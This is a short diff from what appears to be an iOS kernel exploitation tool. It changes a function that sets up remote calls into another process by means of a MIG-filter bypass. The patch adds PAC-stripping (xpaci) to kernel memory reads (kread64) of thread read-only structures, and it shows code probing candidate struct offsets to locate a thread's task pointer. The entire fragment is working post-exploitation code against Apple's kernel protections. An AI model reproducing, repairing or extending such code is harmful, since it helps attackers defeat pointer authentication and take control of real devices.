@@ -5513,7 +5513,7 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
     }
     RC_DEBUG("[%s:%d] dummyThreadAddr=%#llx\n",
              __FUNCTION__, __LINE__, dummyThreadAddr);
-    uint64_t dummyThreadTro = kread64(dummyThreadAddr + off_thread_t_tro);
+    uint64_t dummyThreadTro = xpaci(kread64(dummyThreadAddr + off_thread_t_tro));  // t_tro is PAC-stored
     if (is_kaddr_valid(dummyThreadTro))
         kread_note_ro_object(dummyThreadTro);  // thread_ro: untagged RO partition
     // NOTE: no early invalid return here -- the t_tro discriminator
@@ -5539,7 +5539,7 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
         if (curTroTask != wantTask) {
             const uint32_t cands[6] = {0x408, 0x410, 0x418, 0x420, 0x428, 0x430};
             for (int ci = 0; ci < 6; ci++) {
-                uint64_t tro = kread64(dummyThreadAddr + cands[ci]);
+                uint64_t tro = xpaci(kread64(dummyThreadAddr + cands[ci]));
                 if (!is_kaddr_valid(tro)) continue;
                 kread_note_ro_object(tro);
                 uint64_t back = rc_plain_kernel_ptr(kread64(tro + off_thread_ro_tro_task));
@@ -5561,7 +5561,7 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
             }
         }
     }
-    dummyThreadTro = kread64(dummyThreadAddr + off_thread_t_tro);
+    dummyThreadTro = xpaci(kread64(dummyThreadAddr + off_thread_t_tro));
     if (is_kaddr_valid(dummyThreadTro))
         kread_note_ro_object(dummyThreadTro);
     if (!is_kaddr_valid(dummyThreadTro)) {
